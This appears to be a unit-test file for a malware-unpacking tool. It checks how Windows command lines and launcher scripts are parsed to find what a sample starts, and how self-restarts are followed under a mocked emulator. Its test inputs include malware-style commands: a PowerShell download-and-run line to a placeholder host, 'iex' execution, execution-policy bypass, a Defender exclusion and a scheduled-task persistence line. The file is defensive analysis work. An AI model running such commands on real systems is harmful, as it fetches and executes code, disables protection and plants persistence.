@@ -1,0 +1,234 @@
+"""Which file a command line runs, what that program begins with, and how a sample's own restarts are followed."""
+
+from hashlib import sha256
+from pathlib import Path
+import tempfile
+from types import SimpleNamespace
+import unittest
+from unittest.mock import patch
+
+import unpack_child
+from tests.test_cli import pe_fixture
+from unpack import LayerWalker, Payload
+from unpack_oep import NothingUnpacked
+from unpack_start import Launch, Start, command_parts, dll_invocation, script_commands, split_command_line, started_as
+
+PATH = r"C:\My Files\a.exe"
+
+
+class CommandLineTests(unittest.TestCase):
+    def test_arguments_split_like_on_windows(self):
+        for line, arguments in ((r'a.exe "one two" three', ["a.exe", "one two", "three"]),
+                                (r'"C:\My Files\a.exe" x\"y', [PATH, 'x"y']),
+                                (r'a.exe a\\b "c\\" d', ["a.exe", r"a\\b", "c\\", "d"]),
+                                ('a.exe ""', ["a.exe", ""])):
+            self.assertEqual(split_command_line(line), arguments, line)
+
+    def test_dll_runners_keep_the_export_and_its_arguments(self):
+        self.assertEqual(dll_invocation(r'rundll32 "C:\My Files\a.dll",#23 token words'),
+                         (r"C:\My Files\a.dll", (("rundll32", "#23", "token words"),)))
+        self.assertEqual(dll_invocation(r'regsvr32 /u /n /i:"token words" "C:\My Files\a.dll"'),
+                         (r"C:\My Files\a.dll", (("uninstall", "DllInstall", "token words"),)))
+
+    def test_only_what_a_command_runs_counts_as_started(self):
+        def launches(command):
+            return [match for part in command_parts(command) if (match := started_as(part, PATH))]
+
+        quoted = f'"{PATH}"'
+        runs = {PATH: "", f"{quoted} /s": " /s", "a.exe": "", r"%TEMP%\a.exe": "", f'cmd /c start "" {quoted}': "",
+                f'cmd.exe /c "{quoted} /s"': " /s", f"cmd /c ping -n 3 127.0.0.1 > nul & {PATH}": "",
+                rf'"C:\Windows\System32\rundll32.exe" {PATH},Start': "",
+                f'powershell -ExecutionPolicy Bypass -File "{PATH}"': "",
+                f"powershell Start-Process '{PATH}' -ArgumentList '-k 7'": " -k 7",
+                f"powershell -ep bypass -w hidden {PATH}": "", f"powershell -c \"$p='{PATH}'; Start-Process $p\"": "",
+                f"powershell -c \"iwr http://b.c/a.exe -OutFile '{PATH}'; & '{PATH}'\"": "",
+                f"powershell -c \"if (Test-Path '{PATH}') {{ start '{PATH}' }}\"": "", f'{quoted} "A&B"': ' "A&B"',
+                f'cmd /c "{quoted} "A|B" & del x"': ' "A|B"', f'cmd /c if exist {quoted} start "Title" /min {quoted} /k': " /k",
+                f'cmd /c cmd /c "ping 1 & {quoted} z"': " z", f"powershell -c \"Start-Process '{PATH}' -ArgumentList 'x;y'\"": " x;y",
+                f"powershell -c \"gc x | iex; & '{PATH}' 'A&B'\"": " 'A&B'"}
+        for command, rest in runs.items():
+            self.assertEqual(launches(command), [(quoted + rest, "started")], command)
+        for rest in ("", " -q"):
+            self.assertEqual(launches(f'schtasks /create /tn x /tr "{PATH}{rest}" /sc daily'), [(quoted + rest, "scheduled")])
+        for command in (f"notepad.exe {PATH}", r"C:\Windows\notepad.exe a.exe", f'"C:\\Program Files\\b.exe" "{PATH}"', "aa.exe",
+                        f"cmd /c del {PATH}", rf'"C:\Windows\cmd.exe" /c copy "{PATH}" C:\b.exe', r"C:\Other\a.exe",
+                        f"powershell Add-MpPreference -ExclusionPath '{PATH}'", "powershell -NoProfile -Command Get-FileHash a.exe",
+                        f"powershell -c \"$p='{PATH}'; Remove-Item $p\"", f"notepad.exe & {quoted}", f'cmd /c echo "x & {PATH}"'):
+            self.assertEqual(launches(command), [], command)
+        self.assertEqual(launches(f"powershell Start-Process tool.exe -ArgumentList '{PATH}'"), [])
+
+    def test_a_path_without_a_drive_counts_from_the_current_folder(self):
+        for command, runs in ((r"tools\a.exe /x", True), (r".\tools\a.exe", True), (r"tools\a /x", True),
+                              (r"other\a.exe", False), ("a.exe", False)):
+            self.assertEqual(bool(started_as(command, r"C:\Work\tools\a.exe", r"C:\Work")), runs, command)
+        self.assertIsNone(started_as(r"other\a.exe", r"C:\Work\tools\a.exe"))
+
+    def test_scripts_are_read_for_what_they_start(self):
+        def commands(name, text):
+            return list(script_commands(f"C:\\Temp\\{name}", text.encode(), lambda line: line.replace("%TEMP%", "C:\\Temp")))
+        self.assertEqual(commands("go.bat", '@echo off\nset "N=a.exe"\nstart "" "%TEMP%\\%N%" -x\n"%~dp0b.exe"'),
+                         ['cmd /s /c "echo off"', 'cmd /s /c "start "" "C:\\Temp\\a.exe" -x"', 'cmd /s /c ""C:\\Temp\\b.exe""'])
+        self.assertEqual(commands("go.vbs", 'Set s = CreateObject("WScript.Shell")\ns.Run "C:\\Temp\\a.exe", 0'),
+                         ["C:\\Temp\\a.exe"])
+        self.assertEqual(commands("go.vbs", 'p = "%TEMP%\\a.exe"\ns.Run """" & p & """ /q", 0, True'), ['"C:\\Temp\\a.exe" /q'])
+        self.assertEqual(commands("go.js", r"""new ActiveXObject('Shell.Application').ShellExecute("C:\\Temp\\a.exe", '/q', "", "open", 0)"""),
+                         ["C:\\Temp\\a.exe /q"])
+        self.assertEqual(commands("go.ps1", "$p = 'C:\\Temp\\a.exe'\nStart-Process $p"), ["powershell -Command Start-Process C:\\Temp\\a.exe"])
+        self.assertEqual(commands("go.txt", "C:\\Temp\\a.exe"), [])
+
+    def test_powershell_file_arguments_reach_the_program_it_starts(self):
+        path = r"C:\Temp\launch.ps1"
+        command, = command_parts(f'powershell -NoProfile -File "{path}" "two words"')
+        line, _ = started_as(command, path)
+        code = b"param([string]$token)\nStart-Process 'C:\\Temp\\a.exe' -ArgumentList $token"
+        action, = script_commands(path, code, str, line)
+        self.assertEqual(action, "powershell -Command Start-Process 'C:\\Temp\\a.exe' -ArgumentList 'two words'")
+
+    def test_a_dropped_program_finds_its_companions_and_its_arguments(self):
+        program, data = "C:\\Temp\\two.exe", "C:\\Temp\\store.dat"
+        starts = Start.of_payloads([(f"written to {program}", "file-00.exe", b"MZ"), (f"written to {data}", "file-01.dat", b"key"),
+                                    ("in memory", "payload.exe", b"MZ2")], [vars(Launch(program, f'"{program}" 1234'))])
+        self.assertEqual((starts[0].program, starts[0].command), (program, f'"{program}" 1234'))
+        self.assertEqual([item["path"] for item in starts[0].disk.values()], [data])
+        self.assertEqual(starts[2].command, '"C:\\Users\\Alex\\Desktop\\payload.exe"')
+        self.assertEqual(len(starts[2].disk), 2)
+        child, = Start.of_payloads([("written to C:\\next.exe", "next.exe", b"MZ3")], [], inherited=starts[0].disk)
+        self.assertEqual(child.disk[data.casefold()]["data"], b"key")
+
+    def test_a_child_can_read_the_parent_file_with_its_overlay(self):
+        parent = Start.first(b"MZstub+overlay", "setup.exe")
+        child, = Start.of_payloads([(r"written to C:\child.exe", "child.exe", b"MZ child")], [],
+                                   inherited=parent.disk_for_children())
+        self.assertEqual(child.disk[parent.program.casefold()]["data"], b"MZstub+overlay")
+
+    def test_different_read_only_parents_do_not_repeat_the_same_start(self):
+        launch = Launch(PATH, f'"{PATH}"')
+        one = Start(b"MZ", launch, Start.first(b"first", "parent.exe").disk_for_children())
+        two = Start(b"MZ", launch, Start.first(b"second", "other.exe").disk_for_children())
+        self.assertEqual(one.state(), two.state())
+        two.disk["c:\\key.dat"] = {"data": b"changed"}
+        self.assertNotEqual(one.state(), two.state())
+
+    def test_the_same_contents_can_start_in_several_ways(self):
+        one, two = "C:\\one\\a.exe", "C:\\two\\a.exe"
+        launches = [Launch(one, "a.exe 1"), Launch(one, "a.exe 2", order=2), Launch(two, "a.exe 3", order=1)]
+        start, = Start.of_payloads([(f"written to {one}", "file-00.exe", b"MZ")], list(map(vars, launches)),
+                                   [(two, b"MZ")])
+        self.assertEqual([(way.program, way.command) for way in (start, *start.of(b"MZ unpacked").others)],
+                         [(one, "a.exe 1"), (two, "a.exe 3"), (one, "a.exe 2")])
+
+    def test_depth_limit_only_reaches_the_program_above_it(self):
+        walker = LayerWalker(None, SimpleNamespace(max_output=1, time_limit=1, recursive=True), None)
+        walker.layers = [dict(id=i, parent=parent, status=status, run=run, executable=True, format="pe", size=i,
+                              path=str(i), sha256=str(i)) for i, (parent, status, run) in enumerate([
+                                  (None, "payload-extracted", None), (0, "inspected", "started"),
+                                  (0, "inspected", "released"), (2, "partial", "released")])]
+        walker.layers[3]["depth_limit"] = True
+        self.assertNotIn("depth_limit", walker.final_result())
+        walker.layers[3]["parent"] = 1
+        self.assertTrue(walker.final_result()["depth_limit"])
+
+    def test_a_memory_prefix_donates_its_launch_only_to_a_unique_file(self):
+        prefix = bytes(pe_fixture())
+        launch = Start(prefix, Launch(PATH, f'"{PATH}" pass'))
+        memory = Payload("carve.exe", "file in memory", prefix, "started", start=launch)
+        complete = Payload("complete.exe", "decoded", prefix + b"overlay")
+        twin = Payload("other.exe", "decoded", prefix + b"overlay plus extra data")
+        parent = {"id": 0, "depth": 0, "name": "loader.exe"}
+        for files in ((memory, complete), (memory, twin, complete)):
+            with self.subTest(files=len(files)):
+                walker = LayerWalker(None, SimpleNamespace(max_output=1, time_limit=1, recursive=True), None)
+                with patch.object(walker, "visit", return_value={}) as visit:
+                    walker.follow(files, parent)
+                if len(files) == 2:
+                    entry, = visit.call_args_list
+                    self.assertEqual((entry.args[0], entry.kwargs["run"]), (complete.data, "started"))
+                    self.assertEqual((entry.kwargs["start"].data, entry.kwargs["start"].command),
+                                     (complete.data, launch.command))
+                else:
+                    self.assertEqual([call.args[0] for call in visit.call_args_list], [item.data for item in files])
+
+
+class RestartTests(unittest.TestCase):
+    """The emulator is replaced by a table: what each command line of the sample does."""
+
+    def follow(self, table, ways=()):
+        first = Start.first(b"MZ sample", "a.exe")
+
+        def restart(name):
+            return Start(first.data, Launch(first.program, f'"{first.program}" {name}'.strip()))
+
+        first.others = tuple(map(restart, ways))
+        seen = []
+
+        def run(data, pe, start, folder, timeout, sys32_dir):
+            argument = start.command.partition('" ')[2]
+            seen.append(argument)
+            payload, following = table[argument]
+            details = {"behavior": {"commands": [f"from {argument}"]}, "dumped_payloads": [],
+                       "started_files": [], "starts": list(map(restart, following))}
+            folder.mkdir(parents=True)
+            (folder / "backend.log").write_text(f"log of {argument}\n")
+            if payload is None:
+                raise NothingUnpacked("nothing", details)
+            (folder / "payload").write_bytes(payload)
+            details["dumped_payloads"].append({"path": "payload", "kind": "pe", "origin": "in memory", "started": True,
+                                               "sha256": sha256(payload).hexdigest()})
+            return b"", None, None, [], details
+
+        with tempfile.TemporaryDirectory() as folder, patch("unpack_unicorn.run_unicorn_unpack", run):
+            pe = SimpleNamespace()
+            try:
+                details = unpack_child.follow_starts(pe, first, Path(folder), 60, None)[4]
+            except NothingUnpacked as exc:
+                details = exc.details
+            left = sorted(path.name for path in Path(folder).iterdir())
+            return seen, details, left, (Path(folder) / "backend.log").read_text()
+
+    def test_restarts_are_followed_until_one_gives_a_program(self):
+        seen, details, left, log = self.follow({"": (None, ["one", "two"]), "one": (None, []), "two": (b"MZ inner", ["three"])})
+        self.assertEqual(seen, ["", "one", "two"])
+        self.assertEqual([command.rpartition(" ")[2] for command in details["restarts"]], ["one", "two"])
+        self.assertEqual(details["behavior"]["commands"], ["from ", "from one", "from two"])
+        self.assertEqual(left, ["backend.log", "payload"])
+        self.assertIn("log of two", log)
+
+    def test_a_sample_that_starts_itself_forever_ends(self):
+        self.assertEqual(self.follow({"": (None, [""])})[0], [""])
+        seen, details, _, _ = self.follow({"": (None, ["1"]), "1": (None, ["2"]), "2": (None, ["3"]), "3": (None, ["4"])})
+        self.assertEqual(len(seen), unpack_child.MAX_RUNS)
+        self.assertEqual(len(details["restarts"]), unpack_child.MAX_RUNS - 1)
+
+    def test_a_program_that_ran_at_once_is_enough(self):
+        seen, details, _, _ = self.follow({"": (b"MZ inner", ["again"])})
+        self.assertEqual(seen, [""])
+        self.assertNotIn("restarts", details)
+
+    def test_a_failed_restart_preserves_the_first_payload_and_reports_the_error(self):
+        seen, details, left, _ = self.follow({"": (b"MZ first", [])}, ["missing"])
+        self.assertEqual(seen, ["", "missing"])
+        self.assertEqual(details["emulator_error"], "KeyError: 'missing'")
+        self.assertIn("payload", left)
+
+    def test_a_run_with_reported_errors_still_contributes_to_the_result(self):
+        details = {"emulator_error": "KeyError: 'whole'", "dumped_payloads": [], "starts": [Start.first(b"MZ", "b.exe")]}
+        with tempfile.TemporaryDirectory() as folder, patch("unpack_unicorn.run_unicorn_unpack") as run:
+            run.side_effect = [NothingUnpacked("nothing", details), (b"", b"MZ", None, [], {"dumped_payloads": []})]
+            destination = Path(folder)
+            (destination / "run2").mkdir()
+            result = unpack_child.follow_starts(None, Start.first(b"MZ", "a.exe"), destination, 60, None)
+            self.assertEqual(result[4]["emulator_error"], "KeyError: 'whole'")
+
+    def test_argument_case_matters(self):
+        seen, _, _, _ = self.follow({"": (None, ["first", "First"]), "first": (None, []), "First": (None, [])})
+        self.assertEqual(seen, ["", "first", "First"])
+
+    def test_each_way_in_which_another_program_starts_it_counts(self):
+        seen, details, left, _ = self.follow({"": (b"MZ first", ["again"]), "/b": (None, []), "/c": (b"MZ second", [])}, ["/b", "/c"])
+        self.assertEqual(seen, ["", "/b", "/c"])
+        self.assertEqual([item["path"] for item in details["dumped_payloads"]], ["payload", "dumped/run3-payload"])
+        self.assertEqual(left, ["backend.log", "dumped", "payload"])
+
+
+if __name__ == "__main__":
+    unittest.main()
